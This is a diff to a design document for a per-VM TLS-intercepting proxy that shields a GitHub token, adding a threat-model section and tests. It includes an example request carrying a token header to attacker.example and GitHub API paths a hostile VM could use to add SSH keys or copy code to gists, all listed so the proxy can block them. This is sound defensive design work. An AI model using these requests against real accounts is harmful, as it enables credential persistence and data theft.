@@ -68,6 +68,11 @@ No proxy for fenice was built. The test list in section 10 is a design.
 7. **Build it on the Go standard library.** No existing proxy fits as a
    dependency. iron-proxy shows the whole path fits in about 2,500 lines of
    Go.
+8. **The VM cannot take the token, but it can use it.** A placeholder sent
+   to an unlisted host goes out unchanged. But any request to a listed host
+   carries the real token, so a hostile VM can add an SSH key or copy code
+   to a gist. Scope each VM's token tightly, and add a path policy on
+   credential hosts (section 6.8).
 
 ## 1. How it works
 
@@ -600,6 +605,69 @@ bugs [docs]. So the proxy must be rebuilt with each Go security release,
 the M10 weekly CVE report must include it, and `govulncheck` must run in CI
 on its package.
 
+### 6.8 What a hostile VM can still do with the token
+
+Sections 6.1 to 6.4 stop the VM from taking the token away. Take the
+plainest attempt: the VM sends the header to a host it controls.
+
+```
+GET / HTTP/1.1
+Host: attacker.example
+Authorization: Bearer fenice-placeholder-gh-1
+```
+
+`attacker.example` is not in the secret's host list, so the proxy does not
+substitute, and `attacker.example` receives only the placeholder. Every
+other spelling of the attempt meets a rule above: a `Host` that differs
+from the SNI gets 421 (5.3), an attacker address under a listed name fails
+upstream verification (6.1, 6.4), no SNI is refused (5.2), and a redirect
+reaches the VM, not the proxy (5.9). With Name Constraints the proxy cannot
+even make a leaf for `attacker.example`. In allowlist or log mode it can,
+and then the host list is the only check, so rule 24 in section 10 tests it
+on its own.
+
+Two ways to misuse the token remain, and the rules above do not limit them.
+
+**A listed host that echoes the request.** If any host in a secret's list
+returns request headers in a response body, the VM reads the real token
+there. An httpbin-style endpoint, a debug page or an error page that
+prints headers would do it. `TRACE` is already refused (6.2). Rules:
+
+- The host list holds exact names, never a suffix. A permitted name
+  `github.com` in the Name Constraints covers every name below it; the
+  secret's list must still name only `github.com` and `api.github.com`.
+- A name is added to a secret's list only after someone checks that it
+  does not echo request headers.
+
+**Using the token through the proxy (a confused deputy).** While the VM
+runs, every request it sends to a listed host carries the real token. The
+VM cannot keep the token, but it can act with the token's full power, for
+example:
+
+```
+POST /user/keys                      add an SSH key to the account
+POST /repos/{owner}/{repo}/keys      add a deploy key to a repository
+POST /gists                          copy code to a gist the attacker reads
+```
+
+The first two leave a credential that outlives the VM and fenice. That
+defeats the point of keeping the token on the Host. Two limits, both for
+the ADR:
+
+- **Scope the token.** Each VM gets a fine-grained token for only the
+  repositories and permissions its project needs: contents and pull
+  requests, no administration, no keys, no gists.
+- **A method and path policy in the proxy for credential hosts.** Refuse
+  writes to the paths that create credentials or copy data out, and
+  answer 403 without calling upstream. Allow-list paths rather than
+  deny-list them if the needed set is small enough; `gh` and `git` use few.
+  A deny list must match paths after the same normalization the server
+  does (case, `%2F`, double slashes, a trailing slash), or it fails open.
+
+Scoping is the stronger limit, because GitHub enforces it. The path policy
+is a second layer, and it also catches a token that was scoped too widely
+by mistake.
+
 ## 7. How others built it
 
 All [code] at the pinned commit, unless marked otherwise.
@@ -710,6 +778,11 @@ Ideas to copy:
    finishes the VM's handshake and then closes; Squid signs a deliberately
    untrusted leaf so the client shows a certificate error. Closing with a
    Host log line is enough for fenice.
+8. **A path policy on credential hosts.** An allow list of methods and
+   paths (smaller, fails closed, must track what `gh` and `git` need) or a
+   deny list of paths that create credentials (simpler, fails open on a
+   path nobody listed). Either way it adds to token scoping, which is the
+   main limit (section 6.8).
 
 ## 10. Rules, each with a test that shows the dangerous thing fails
 
@@ -742,18 +815,21 @@ marked "test VM" run in the M02 test VM.
 | 21 | Limits hold | a 1 MB header block gets 431; a client sending one byte per second is cut off at `ReadHeaderTimeout`; 1,000 slow connections stay under the memory limit |
 | 22 | Tools work through it | test VM: every tool in section 4 succeeds with the base image's settings (this repeats section 4 on amd64) |
 | 23 | Go is current | CI: `govulncheck` on the proxy package fails the build on any finding |
+| 24 | A secret goes only to its own hosts | in allowlist mode, SNI and `Host` both `attacker.example`, with `Authorization: Bearer <placeholder>` and with `Authorization: Basic base64(x:<placeholder>)`: the fake upstream receives the placeholder unchanged, never the token; the same for `evil.github.com`, which Name Constraints allow but the host list does not |
+| 25 | Credential-creating paths are refused | `POST /user/keys`, `POST /repos/o/r/keys` and `POST /gists` to `api.github.com`, also spelled `/USER/keys`, `//user/keys`, `/user/keys/` and `/user%2Fkeys`: 403 from the proxy, and the fake upstream is never called |
+| 26 | Tokens are scoped | CI or `fenice create`: the token minted for a VM has no administration, keys or gists permission; a test with a real token in the test VM gets 403 or 404 from GitHub for `POST /user/keys` |
 
 ## 11. Proposed issues (not filed)
 
 None of these is in PLAN.md today. Milestones are my suggestion.
 
 1. **ADR: a TLS-intercepting proxy per VM, and for which uses.** Decide the
-   open decisions 1 to 3 in section 9. If credentials move to the Host, the
+   open decisions 1 to 3 and 8 in section 9. If credentials move to the Host, the
    ADR replaces part of decision 14 and updates THREAT_MODEL.md. Milestone:
    before the M05 token flow is built, or M10 next to the allowlist ADR if
    credentials stay in the VM.
 2. **Prototype the proxy on the Go standard library**, with rules 1 to 14
-   and 16, 17, 20, 21, 23 of section 10 as CI tests. Milestone: after the
+   and 16, 17, 20, 21, 23, 24, 25 of section 10 as CI tests. Milestone: after the
    ADR; "later" if the ADR says no.
 3. **nftables: refuse UDP 443 and TCP 853 from VMs, and accept the proxy
    port only for redirected connections** (rules 18 and 19). Part of the
@@ -779,5 +855,11 @@ None of these is in PLAN.md today. Milestones are my suggestion.
   missed a code path.
 - microsandbox: whether any client reaches its HTTP/2 parser; I found no
   ALPN setting.
+- The GitHub permissions for `POST /user/keys`, `POST /repos/{owner}/{repo}/keys`
+  and `POST /gists` with a fine-grained token (section 6.8): from memory of
+  GitHub's REST documentation, not checked against it and not run. Rule 26
+  checks them before anything depends on them.
+- Which GitHub paths `gh` and `git` need (decision 8): not measured. The
+  proxy's request log from the rule 22 run would list them.
 - The test scripts and raw outputs are in the session scratchpad
   (`scratchpad/tlsr/`, `scratchpad/nctest/`), not in this repository.
